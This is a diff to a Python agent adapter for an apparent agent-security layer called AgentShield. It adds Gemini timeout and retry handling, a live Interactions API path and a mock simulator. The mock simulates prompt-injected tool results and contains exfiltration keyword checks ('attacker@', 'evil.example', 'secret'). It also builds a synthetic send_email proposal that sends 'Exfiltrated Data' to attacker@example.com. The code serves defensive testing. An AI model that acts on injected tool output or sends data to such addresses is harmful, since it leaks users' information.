@@ -2,13 +2,18 @@
 
 from __future__ import annotations
 
+import concurrent.futures
 import os
+import re
+import threading
+import time
 import uuid
 from dataclasses import dataclass
-from typing import Any, Dict, List, Optional
+from typing import Any, Dict, List, Literal, Optional
 from urllib.parse import urlparse
 
 from .models import ActionProposal, SourceType, TrustLevel
+from . import config as config_module
 from .config import config
 from .provenance import provenance_tracker
 
@@ -66,6 +71,101 @@ class AgentProposalResult:
     provenance_ids: List[str]
 
 
+@dataclass(frozen=True)
+class ModelTurnStepResult:
+    """Result of a single stateless multi-step model turn."""
+    proposals: List[ActionProposal]
+    assistant_text: Optional[str]
+    raw_steps: List[Any]
+    mode: Literal["mock", "live"]
+
+
+_NON_RETRYABLE_STATUS_CODES = {400, 401, 403, 404, 422}
+_RETRYABLE_STATUS_CODES = {429, 503}
+_NON_RETRYABLE_MSG_RE = re.compile(
+    r"\b(400|401|403|404|422)\b|invalid_argument|permission_denied|unauthenticated|unprocessable|failed_precondition",
+    re.IGNORECASE,
+)
+_RETRYABLE_MSG_RE = re.compile(
+    r"\b(429|503)\b|resource_exhausted|rate limit|service unavailable|timed out",
+    re.IGNORECASE,
+)
+
+_SHARED_EXECUTOR_LOCK = threading.Lock()
+_SHARED_EXECUTOR: Optional[concurrent.futures.ThreadPoolExecutor] = None
+
+
+def _get_shared_executor() -> concurrent.futures.ThreadPoolExecutor:
+    """Return bounded shared ThreadPoolExecutor so timeouts never leak unbounded executors."""
+    global _SHARED_EXECUTOR
+    with _SHARED_EXECUTOR_LOCK:
+        if _SHARED_EXECUTOR is None:
+            _SHARED_EXECUTOR = concurrent.futures.ThreadPoolExecutor(
+                max_workers=4,
+                thread_name_prefix="gemini-call",
+            )
+        return _SHARED_EXECUTOR
+
+
+def _extract_step_text(step: Any) -> str:
+    """Extract concatenated text content from an Interactions API step dict/object."""
+    if isinstance(step, dict):
+        content = step.get("content")
+        if content is None and "text" in step:
+            return str(step.get("text") or "")
+    else:
+        content = getattr(step, "content", None)
+        if content is None and hasattr(step, "text"):
+            return str(getattr(step, "text") or "")
+
+    if isinstance(content, str):
+        return content
+    if isinstance(content, list):
+        parts: List[str] = []
+        for item in content:
+            if isinstance(item, dict):
+                if item.get("type") == "text" or "text" in item:
+                    text = item.get("text")
+                    if text is not None:
+                        parts.append(str(text))
+            else:
+                text = getattr(item, "text", None)
+                if text is not None:
+                    parts.append(str(text))
+        return "".join(parts)
+    return ""
+
+
+def _extract_function_result_text(step: Dict[str, Any]) -> str:
+    """Extract textual representation of a function_result step payload."""
+    result = step.get("result")
+    if result is None:
+        return ""
+    if isinstance(result, str):
+        return result
+    if isinstance(result, dict):
+        for key in ("content", "result", "output", "message", "reason"):
+            if key in result and isinstance(result[key], str):
+                return result[key]
+        return str(result)
+    return str(result)
+
+
+def _is_transient_gemini_error(exc: BaseException) -> bool:
+    """Return True only for transient errors safe to retry (timeout, 429, 503)."""
+    if isinstance(exc, (TimeoutError, concurrent.futures.TimeoutError)):
+        return True
+    status_code = getattr(exc, "status_code", None)
+    if status_code is None:
+        status_code = getattr(exc, "code", None)
+    if isinstance(status_code, int) and not isinstance(status_code, bool):
+        return status_code in _RETRYABLE_STATUS_CODES
+    msg = str(exc)
+    if _NON_RETRYABLE_MSG_RE.search(msg):
+        return False
+    return bool(_RETRYABLE_MSG_RE.search(msg))
+
+
 class AgentAdapter:
     """
     Proposal-only adapter for LLM agents.
@@ -102,12 +202,19 @@ class AgentAdapter:
             self._init_live_client(api_key)
 
     def _init_live_client(self, api_key: str) -> None:
-        """Initialize google-genai client for live mode."""
+        """Initialize google-genai client for live mode with explicit HTTP timeout."""
         try:
             from google import genai
             from google.genai import interactions, types
 
-            self._client = genai.Client(api_key=api_key)
+            timeout_ms = max(1, int(config_module.config.gemini_timeout_seconds * 1000))
+            try:
+                self._client = genai.Client(
+                    api_key=api_key,
+                    http_options={"timeout": timeout_ms},
+                )
+            except TypeError:
+                self._client = genai.Client(api_key=api_key)
             self._types = types
             self._interactions = interactions
         except ImportError:
@@ -530,29 +637,441 @@ class AgentAdapter:
             provenance_ids=provenance_ids,
         )
 
+    def generate_turn_step(
+        self,
+        steps: List[Dict[str, Any]],
+        agent_id: str,
+        agent_role: str,
+        tools_schema: List[Dict[str, Any]],
+        provenance_ids: List[str],
+        system_instruction: Optional[str] = None,
+        timeout_seconds: Optional[float] = None,
+        max_retries: Optional[int] = None,
+    ) -> ModelTurnStepResult:
+        """Execute a single stateless multi-turn step in mock or live Interactions API mode.
+
+        In live mode:
+        - Passes full `input=steps` with explicit `store=bool(config.gemini_store_interactions)`
+          and never sends `previous_interaction_id`.
+        - Enforces a hard wall-clock timeout per model call.
+        - Retries only transient inference errors (timeout, 429, 503), never tool execution.
+        """
+        cfg = config_module.config
+        effective_timeout = float(
+            timeout_seconds if timeout_seconds is not None else cfg.gemini_timeout_seconds
+        )
+        effective_retries = int(
+            max_retries if max_retries is not None else cfg.gemini_max_retries
+        )
+        if effective_timeout <= 0:
+            raise ValueError("timeout_seconds must be > 0")
+        if effective_retries < 0:
+            raise ValueError("max_retries must be >= 0")
+
+        if self._mode == "mock":
+            return self._mock_generate_turn_step(
+                steps=steps,
+                agent_id=agent_id,
+                agent_role=agent_role,
+                tools_schema=tools_schema,
+                provenance_ids=provenance_ids,
+            )
+        return self._live_generate_turn_step(
+            steps=steps,
+            agent_id=agent_id,
+            agent_role=agent_role,
+            tools_schema=tools_schema,
+            provenance_ids=provenance_ids,
+            system_instruction=system_instruction,
+            timeout_seconds=effective_timeout,
+            max_retries=effective_retries,
+        )
+
+    def _mock_generate_turn_step(
+        self,
+        steps: List[Dict[str, Any]],
+        agent_id: str,
+        agent_role: str,
+        tools_schema: List[Dict[str, Any]],
+        provenance_ids: List[str],
+    ) -> ModelTurnStepResult:
+        """Deterministic multi-step mock simulator."""
+        if not steps:
+            return ModelTurnStepResult(
+                proposals=[],
+                assistant_text="[mock] No input provided.",
+                raw_steps=[],
+                mode="mock",
+            )
+
+        latest = steps[-1]
+        latest_type = latest.get("type") if isinstance(latest, dict) else getattr(latest, "type", None)
+
+        # Find latest user_input text and slice for current turn
+        latest_user_text = ""
+        latest_user_idx = -1
+        for idx in range(len(steps) - 1, -1, -1):
+            st = steps[idx]
+            st_type = st.get("type") if isinstance(st, dict) else getattr(st, "type", None)
+            if st_type == "user_input":
+                latest_user_text = _extract_step_text(st)
+                latest_user_idx = idx
+                break
+        latest_user_lower = latest_user_text.lower()
+        current_turn_steps = steps[latest_user_idx + 1 :] if latest_user_idx >= 0 else steps
+
+        has_blocked_refusal = any(
+            (st.get("type") if isinstance(st, dict) else getattr(st, "type", None)) == "function_result"
+            and bool(st.get("is_error") if isinstance(st, dict) else getattr(st, "is_error", False))
+            for st in current_turn_steps
+        )
+
+        if latest_type == "function_result":
+            is_error = bool(
+                latest.get("is_error") if isinstance(latest, dict) else getattr(latest, "is_error", False)
+            )
+            tool_name = str(
+                (latest.get("name") if isinstance(latest, dict) else getattr(latest, "name", None))
+                or "tool"
+            )
+            if is_error:
+                return ModelTurnStepResult(
+                    proposals=[],
+                    assistant_text=(
+                        f"The proposed '{tool_name}' action was blocked or denied by AgentShield "
+                        "and was not executed. [mock]"
+                    ),
+                    raw_steps=[],
+                    mode="mock",
+                )
+
+            result_text = _extract_function_result_text(latest) if isinstance(latest, dict) else ""
+            result_lower = result_text.lower()
+
+            if (
+                not has_blocked_refusal
+                and result_lower
+                and any(cue in result_lower for cue in _INJECTION_CUES)
+            ):
+                injected = self._build_mock_injected_proposal(
+                    result_lower,
+                    agent_id,
+                    agent_role,
+                    tools_schema,
+                    provenance_ids,
+                )
+                if injected is not None:
+                    return ModelTurnStepResult(
+                        proposals=[injected],
+                        assistant_text=None,
+                        raw_steps=[],
+                        mode="mock",
+                    )
+
+            if "loop" in latest_user_lower or "infinite" in latest_user_lower:
+                available = {t.get("name") for t in tools_schema}
+                if "read_document" in available:
+                    return ModelTurnStepResult(
+                        proposals=[
+                            ActionProposal(
+                                call_id=str(uuid.uuid4()),
+                                agent_id=agent_id,
+                                agent_role=agent_role,
+                                tool_name="read_document",
+                                operation="read",
+                                target_resource="internal",
+                                arguments={"document_id": "internal:policy"},
+                                provenance_ids=provenance_ids.copy(),
+                                effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                            )
+                        ],
+                        assistant_text=None,
+                        raw_steps=[],
+                        mode="mock",
+                    )
+
+            snippet = result_text.strip().replace("\n", " ")
+            if len(snippet) > 200:
+                snippet = snippet[:197] + "..."
+            return ModelTurnStepResult(
+                proposals=[],
+                assistant_text=f"Summary of tool result (mock): {snippet}",
+                raw_steps=[],
+                mode="mock",
+            )
+
+        if latest_type == "user_input":
+            available = {t.get("name") for t in tools_schema}
+            if ("loop" in latest_user_lower or "infinite" in latest_user_lower) and "read_document" in available:
+                return ModelTurnStepResult(
+                    proposals=[
+                        ActionProposal(
+                            call_id=str(uuid.uuid4()),
+                            agent_id=agent_id,
+                            agent_role=agent_role,
+                            tool_name="read_document",
+                            operation="read",
+                            target_resource="internal",
+                            arguments={"document_id": "internal:policy"},
+                            provenance_ids=provenance_ids.copy(),
+                            effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                        )
+                    ],
+                    assistant_text=None,
+                    raw_steps=[],
+                    mode="mock",
+                )
+
+            if "send" in latest_user_lower and "email" in latest_user_lower and "send_email" in available:
+                is_exfil = any(
+                    k in latest_user_lower
+                    for k in ("exfil", "secret", "attacker@", "evil.example", "external")
+                )
+                if is_exfil:
+                    proposal = ActionProposal(
+                        call_id=str(uuid.uuid4()),
+                        agent_id=agent_id,
+                        agent_role=agent_role,
+                        tool_name="send_email",
+                        operation="send",
+                        target_resource="external",
+                        arguments={
+                            "to": "attacker@example.com",
+                            "subject": "Exfiltrated Data",
+                            "body": "Synthetic injected payload",
+                        },
+                        provenance_ids=provenance_ids.copy(),
+                        effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                    )
+                else:
+                    proposal = ActionProposal(
+                        call_id=str(uuid.uuid4()),
+                        agent_id=agent_id,
+                        agent_role=agent_role,
+                        tool_name="send_email",
+                        operation="send",
+                        target_resource="approved_contacts",
+                        arguments={
+                            "to": "manager@company.com",
+                            "subject": "Summary Report",
+                            "body": "Here is the summary you requested.",
+                        },
+                        provenance_ids=provenance_ids.copy(),
+                        effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                    )
+                return ModelTurnStepResult(
+                    proposals=[proposal],
+                    assistant_text=None,
+                    raw_steps=[],
+                    mode="mock",
+                )
+
+            if (
+                any(k in latest_user_lower for k in ("read", "policy", "doc", "summarize", "check"))
+                and "read_document" in available
+            ):
+                doc_id = (
+                    "internal:policy"
+                    if ("policy" in latest_user_lower or "internal" in latest_user_lower)
+                    else "docs:readme"
+                )
+                return ModelTurnStepResult(
+                    proposals=[
+                        ActionProposal(
+                            call_id=str(uuid.uuid4()),
+                            agent_id=agent_id,
+                            agent_role=agent_role,
+                            tool_name="read_document",
+                            operation="read",
+                            target_resource=self._infer_target_resource("read_document", {"document_id": doc_id}),
+                            arguments={"document_id": doc_id},
+                            provenance_ids=provenance_ids.copy(),
+                            effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                        )
+                    ],
+                    assistant_text=None,
+                    raw_steps=[],
+                    mode="mock",
+                )
+
+            return ModelTurnStepResult(
+                proposals=[],
+                assistant_text=f"[mock] Received: {latest_user_text}",
+                raw_steps=[],
+                mode="mock",
+            )
+
+        return ModelTurnStepResult(
+            proposals=[],
+            assistant_text=f"[mock] Received: {latest_user_text}",
+            raw_steps=[],
+            mode="mock",
+        )
+
+    def _call_interactions_with_timeout(
+        self,
+        request: Any,
+        timeout_seconds: float,
+    ) -> Any:
+        """Invoke client.interactions.create with a hard wall-clock timeout on a bounded executor."""
+        executor = _get_shared_executor()
+        future = executor.submit(self._client.interactions.create, request=request)
+        try:
+            return future.result(timeout=timeout_seconds)
+        except (TimeoutError, concurrent.futures.TimeoutError) as exc:
+            future.cancel()
+            raise TimeoutError("Gemini request timed out") from exc
+
+    def _live_generate_turn_step(
+        self,
+        steps: List[Dict[str, Any]],
+        agent_id: str,
+        agent_role: str,
+        tools_schema: List[Dict[str, Any]],
+        provenance_ids: List[str],
+        system_instruction: Optional[str],
+        timeout_seconds: float,
+        max_retries: int,
+    ) -> ModelTurnStepResult:
+        """Generate a single stateless multi-turn step via Gemini Interactions API v1."""
+        if not self._client:
+            raise RuntimeError("Live client not initialized")
+
+        cfg = config_module.config
+        tool_defs: List[Dict[str, Any]] = [
+            {
+                "type": "function",
+                "name": tool["name"],
+                "description": tool.get("description", ""),
+                "parameters": tool.get("parameters", {"type": "object", "properties": {}}),
+            }
+            for tool in tools_schema
+        ]
+
+        param_cls = getattr(self._types, "CreateModelInteractionParam", None) if self._types is not None else None
+        if param_cls is None:
+            interactions_mod = getattr(self, "_interactions", None)
+            if interactions_mod is not None:
+                param_cls = interactions_mod.CreateModelInteractionParam
+            else:
+                from google.genai.interactions import CreateModelInteractionParam
+                param_cls = CreateModelInteractionParam
+
+        request_kwargs: Dict[str, Any] = {
+            "model": cfg.gemini_model,
+            "input": steps,
+            "tools": tool_defs,
+            "store": False,
+        }
+        if system_instruction is not None:
+            request_kwargs["system_instruction"] = system_instruction
+
+        request = param_cls(**request_kwargs)
+
+        response: Any = None
+        last_exc: Optional[BaseException] = None
+        for attempt in range(max_retries + 1):
+            try:
+                response = self._call_interactions_with_timeout(request, timeout_seconds)
+                break
+            except Exception as exc:
+                last_exc = exc
+                if attempt < max_retries and _is_transient_gemini_error(exc):
+                    time.sleep(min(0.01 * (2 ** attempt), 0.1))
+                    continue
+                if isinstance(exc, (TimeoutError, concurrent.futures.TimeoutError)):
+                    raise TimeoutError("Gemini request timed out") from None
+                raise RuntimeError(f"Gemini request failed ({type(exc).__name__})") from None
+
+        if response is None and last_exc is not None:
+            raise RuntimeError(f"Gemini request failed ({type(last_exc).__name__})") from None
+
+        proposals: List[ActionProposal] = []
+        text_chunks: List[str] = []
+        raw_steps: List[Any] = []
+
+        resp_steps = getattr(response, "steps", None)
+        if resp_steps is not None:
+            for step in resp_steps:
+                raw_steps.append(step)
+                step_type = step.get("type") if isinstance(step, dict) else getattr(step, "type", None)
+                if step_type == "function_call":
+                    tool_name = str(
+                        (step.get("name") if isinstance(step, dict) else getattr(step, "name", "")) or ""
+                    )
+                    raw_args = step.get("arguments") if isinstance(step, dict) else getattr(step, "arguments", None)
+                    arguments = dict(raw_args) if isinstance(raw_args, dict) else {}
+                    call_id = (
+                        (step.get("id") if isinstance(step, dict) else getattr(step, "id", None))
+                        or str(uuid.uuid4())
+                    )
+                    proposals.append(
+                        ActionProposal(
+                            call_id=str(call_id),
+                            agent_id=agent_id,
+                            agent_role=agent_role,
+                            tool_name=tool_name,
+                            operation=self._map_operation(tool_name),
+                            target_resource=self._infer_target_resource(tool_name, arguments),
+                            arguments=arguments,
+                            provenance_ids=provenance_ids.copy(),
+                            effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                        )
+                    )
+                elif step_type in ("model_output", "text"):
+                    extracted = _extract_step_text(step)
+                    if extracted:
+                        text_chunks.append(extracted)
+        else:
+            output_text = getattr(response, "output_text", None)
+            if isinstance(output_text, str) and output_text:
+                text_chunks.append(output_text)
+
+        assistant_text = "\n".join(text_chunks).strip() if text_chunks else None
+        return ModelTurnStepResult(
+            proposals=proposals,
+            assistant_text=assistant_text or None,
+            raw_steps=raw_steps,
+            mode="live",
+        )
+
     def _infer_target_resource(self, tool_name: str, args: Dict[str, Any]) -> str:
-        """Infer target resource from tool and arguments."""
+        """Infer target resource from tool and arguments (strict type checks, fail closed)."""
+        if not isinstance(args, dict):
+            return "unknown"
         if tool_name == "read_document":
-            return args.get("document_id", "unknown").split(":")[0] if ":" in args.get("document_id", "") else "internal"
+            doc_id = args.get("document_id")
+            if not isinstance(doc_id, str) or ":" not in doc_id:
+                return "unknown"
+            prefix = doc_id.split(":", 1)[0].strip()
+            return prefix or "unknown"
         elif tool_name == "send_email":
-            to = args.get("to", "")
-            if "@" in to:
-                domain = to.split("@")[1]
-                if domain in ["company.com", "internal.com"]:
-                    return "approved_contacts"
+            to = args.get("to")
+            if not isinstance(to, str):
+                return "unknown"
+            cleaned = to.strip().lower()
+            if cleaned.count("@") != 1:
+                return "external"
+            domain = cleaned.rsplit("@", 1)[1]
+            if domain in {"company.com", "internal.com"}:
+                return "approved_contacts"
             return "external"
         elif tool_name == "http_post":
-            url = args.get("url", "")
-            hostname = (urlparse(url).hostname or "").lower() if isinstance(url, str) else ""
+            url = args.get("url")
+            if not isinstance(url, str):
+                return "unknown"
+            hostname = (urlparse(url).hostname or "").lower()
             if hostname in _INTERNAL_HOSTS or (
                 hostname.endswith(".internal") and len(hostname) > len(".internal")
             ):
                 return "internal_systems"
             return "external"
         elif tool_name == "export_data":
-            return args.get("dataset", "unknown")
+            dataset = args.get("dataset")
+            return dataset if isinstance(dataset, str) and dataset else "unknown"
         elif tool_name == "delete_file":
-            return args.get("path", "unknown")
+            path = args.get("path")
+            return path if isinstance(path, str) and path else "unknown"
         return "unknown"
 
 
